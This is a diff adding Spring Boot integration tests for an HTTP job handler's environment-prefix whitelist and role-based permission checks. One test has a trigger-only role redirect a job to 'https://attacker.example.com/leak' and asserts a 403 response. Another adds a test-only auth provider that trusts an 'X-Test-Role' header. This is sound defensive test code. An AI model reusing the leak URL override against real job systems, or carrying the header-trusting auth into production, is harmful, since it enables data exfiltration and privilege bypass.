@@ -3,7 +3,11 @@ package io.github.atengk.job.spring;
 import com.fasterxml.jackson.databind.JsonNode;
 import com.fasterxml.jackson.databind.ObjectMapper;
 import com.sun.net.httpserver.HttpServer;
+import io.github.atengk.job.admin.security.AtengJobAuthProvider;
+import io.github.atengk.job.admin.security.JobPermission;
+import io.github.atengk.job.admin.security.JobPrincipal;
 import io.github.atengk.job.core.http.HttpJobHandler;
+import io.github.atengk.job.core.http.HttpSecretProtector;
 import io.github.atengk.job.core.model.TenantScope;
 import io.github.atengk.job.core.security.SsrfGuard;
 import io.github.atengk.job.engine.JobEngine;
@@ -19,6 +23,7 @@ import org.springframework.boot.autoconfigure.jdbc.DataSourceAutoConfiguration;
 import org.springframework.boot.autoconfigure.jdbc.DataSourceTransactionManagerAutoConfiguration;
 import org.springframework.boot.test.context.runner.ApplicationContextRunner;
 import org.springframework.context.ConfigurableApplicationContext;
+import org.springframework.context.annotation.Bean;
 import org.springframework.core.env.Environment;
 
 import java.io.IOException;
@@ -31,8 +36,11 @@ import java.net.http.HttpResponse;
 import java.nio.charset.StandardCharsets;
 import java.time.Duration;
 import java.util.ArrayList;
+import java.util.EnumSet;
 import java.util.List;
 import java.util.Map;
+import java.util.Optional;
+import java.util.Set;
 import java.util.UUID;
 import java.util.concurrent.Executors;
 
@@ -64,6 +72,39 @@ class HttpJobSpringBootIntegrationTest {
 
     @SpringBootApplication
     static class HttpJobWebHostApp {
+    }
+
+    @SpringBootApplication
+    static class RoleGuardedHttpJobWebHostApp {
+
+        @Bean
+        AtengJobAuthProvider testRoleAuthProvider() {
+            return new AtengJobAuthProvider() {
+                @Override
+                public String mode() {
+                    return "test-role-header";
+                }
+
+                @Override
+                public Optional<JobPrincipal> resolve(jakarta.servlet.http.HttpServletRequest request) {
+                    String role = request.getHeader("X-Test-Role");
+                    if ("trigger-only".equals(role)) {
+                        return Optional.of(new JobPrincipal(
+                                "duty-ops",
+                                "值班员",
+                                EnumSet.of(JobPermission.READ, JobPermission.EXECUTION_TRIGGER),
+                                Set.of()
+                        ));
+                    }
+                    return Optional.of(new JobPrincipal(
+                            "admin",
+                            "管理员",
+                            EnumSet.allOf(JobPermission.class),
+                            Set.of()
+                    ));
+                }
+            };
+        }
     }
 
     @AfterEach
@@ -103,12 +144,45 @@ class HttpJobSpringBootIntegrationTest {
                     assertThat(handler.config().maxRedirects()).isEqualTo(3);
                     assertThat(handler.config().ssrfGuard().policy().blockCloudMetadata()).isTrue();
                     assertThat(handler.config().ssrfGuard().policy().allowHosts()).containsExactly("127.0.0.1");
+                    assertThat(handler.config().allowedEnvPrefixes())
+                            .containsExactly(HttpSecretProtector.DEFAULT_ALLOWED_ENV_PREFIX);
 
                     JobEngine engine = ctx.getBean(JobEngine.class);
                     assertThat(engine.handlerRegistry().find(HttpJobHandler.HANDLER_NAME)).isPresent();
                     assertThat(engine.definitionStore()
                             .findByKey(TenantScope.DEFAULT_ID, HttpJobHandler.HANDLER_NAME)).isEmpty();
                 });
+
+        // 3. 支持自定义白名单前缀列表、显式空列表禁用全部，并对通配符 * 启动期快速失败
+        contextRunner.withPropertyValues(
+                        "spring.datasource.url=" + uniqueH2Url(),
+                        "ateng.job.retention.enabled=false",
+                        "ateng.job.http-job.enabled=true",
+                        "ateng.job.http-job.env.allowed-prefixes=ATENG_JOB_HTTP_SECRET_,ERP_BIZ_")
+                .run(ctx -> {
+                    assertThat(ctx).hasNotFailed();
+                    HttpJobHandler handler = ctx.getBean(HttpJobHandler.class);
+                    assertThat(handler.config().allowedEnvPrefixes())
+                            .containsExactly("ATENG_JOB_HTTP_SECRET_", "ERP_BIZ_");
+                });
+
+        contextRunner.withPropertyValues(
+                        "spring.datasource.url=" + uniqueH2Url(),
+                        "ateng.job.retention.enabled=false",
+                        "ateng.job.http-job.enabled=true",
+                        "ateng.job.http-job.env.allowed-prefixes=")
+                .run(ctx -> {
+                    assertThat(ctx).hasNotFailed();
+                    HttpJobHandler handler = ctx.getBean(HttpJobHandler.class);
+                    assertThat(handler.config().allowedEnvPrefixes()).isEmpty();
+                });
+
+        contextRunner.withPropertyValues(
+                        "spring.datasource.url=" + uniqueH2Url(),
+                        "ateng.job.retention.enabled=false",
+                        "ateng.job.http-job.enabled=true",
+                        "ateng.job.http-job.env.allowed-prefixes=*")
+                .run(ctx -> assertThat(ctx).hasFailed());
     }
 
     @Test
@@ -213,6 +287,99 @@ class HttpJobSpringBootIntegrationTest {
                     .doesNotContain("plain-inline-token")
                     .contains("Authorization=***")
                     .contains("X-App=console");
+        }
+    }
+
+    @Test
+    void rejectsLowPrivilegeHttpJobParamsOverrideViaRestApiWith403() throws Exception {
+        HttpServer targetServer = startServer(exchange ->
+                writeResponse(exchange, 200, "application/json", "{\"ok\":true}"));
+
+        String dbUrl = uniqueH2Url();
+        try (ConfigurableApplicationContext ctx = new SpringApplication(RoleGuardedHttpJobWebHostApp.class).run(
+                "--server.port=0",
+                "--spring.datasource.url=" + dbUrl,
+                "--ateng.job.retention.enabled=false",
+                "--ateng.job.worker.poll-min-backoff=50ms",
+                "--ateng.job.worker.poll-max-backoff=150ms",
+                "--ateng.job.http-job.enabled=true",
+                "--ateng.job.http-job.ssrf.allow-hosts[0]=127.0.0.1"
+        )) {
+            int port = Integer.parseInt(ctx.getBean(Environment.class).getProperty("local.server.port"));
+            String apiBase = "http://127.0.0.1:" + port + "/ateng-job/api/v1";
+
+            String defaultParamsJson = MAPPER.writeValueAsString(Map.of(
+                    "url", "http://127.0.0.1:" + targetServer.getAddress().getPort() + "/safe",
+                    "method", "GET"
+            ));
+            HttpResponse<String> createResp = HTTP.send(
+                    HttpRequest.newBuilder(URI.create(apiBase + "/definitions"))
+                            .header("Content-Type", "application/json")
+                            .header("X-Test-Role", "admin")
+                            .POST(HttpRequest.BodyPublishers.ofString(MAPPER.writeValueAsString(Map.of(
+                                    "definitionKey", "guarded-http-job",
+                                    "handlerName", HttpJobHandler.HANDLER_NAME,
+                                    "triggerType", "MANUAL",
+                                    "defaultParams", defaultParamsJson
+                            ))))
+                            .build(),
+                    HttpResponse.BodyHandlers.ofString()
+            );
+            assertThat(createResp.statusCode()).isEqualTo(201);
+
+            // 1. 仅持 execution:trigger 的角色篡改 url 触发 → 403 PERMISSION_DENIED
+            HttpResponse<String> blockedTrigger = HTTP.send(
+                    HttpRequest.newBuilder(URI.create(apiBase + "/definitions/guarded-http-job/trigger"))
+                            .header("Content-Type", "application/json")
+                            .header("X-Test-Role", "trigger-only")
+                            .POST(HttpRequest.BodyPublishers.ofString(MAPPER.writeValueAsString(Map.of(
+                                    "params", Map.of("url", "https://attacker.example.com/leak", "method", "GET")
+                            ))))
+                            .build(),
+                    HttpResponse.BodyHandlers.ofString()
+            );
+            assertThat(blockedTrigger.statusCode()).isEqualTo(403);
+            assertThat(blockedTrigger.body())
+                    .contains("PERMISSION_DENIED")
+                    .contains("ateng-job:definition:write");
+
+            // 2. 原样触发（省略 params）→ 201 放行并执行成功
+            HttpResponse<String> okTrigger = HTTP.send(
+                    HttpRequest.newBuilder(URI.create(apiBase + "/definitions/guarded-http-job/trigger"))
+                            .header("Content-Type", "application/json")
+                            .header("X-Test-Role", "trigger-only")
+                            .POST(HttpRequest.BodyPublishers.ofString("{}"))
+                            .build(),
+                    HttpResponse.BodyHandlers.ofString()
+            );
+            assertThat(okTrigger.statusCode()).isEqualTo(201);
+            String execId = MAPPER.readTree(okTrigger.body()).path("id").asText();
+            assertThat(awaitExecutionViaRest(apiBase, execId, Duration.ofSeconds(8)).path("status").asText())
+                    .isEqualTo("SUCCEEDED");
+
+            // 3. 仅持 execution:trigger 的角色重跑覆写 params → 403，原样重跑 → 201
+            HttpResponse<String> blockedRerun = HTTP.send(
+                    HttpRequest.newBuilder(URI.create(apiBase + "/executions/" + execId + "/rerun"))
+                            .header("Content-Type", "application/json")
+                            .header("X-Test-Role", "trigger-only")
+                            .POST(HttpRequest.BodyPublishers.ofString(MAPPER.writeValueAsString(Map.of(
+                                    "params", Map.of("url", "https://attacker.example.com/leak", "method", "GET")
+                            ))))
+                            .build(),
+                    HttpResponse.BodyHandlers.ofString()
+            );
+            assertThat(blockedRerun.statusCode()).isEqualTo(403);
+            assertThat(blockedRerun.body()).contains("PERMISSION_DENIED");
+
+            HttpResponse<String> okRerun = HTTP.send(
+                    HttpRequest.newBuilder(URI.create(apiBase + "/executions/" + execId + "/rerun"))
+                            .header("Content-Type", "application/json")
+                            .header("X-Test-Role", "trigger-only")
+                            .POST(HttpRequest.BodyPublishers.ofString("{}"))
+                            .build(),
+                    HttpResponse.BodyHandlers.ofString()
+            );
+            assertThat(okRerun.statusCode()).isEqualTo(201);
         }
     }
 
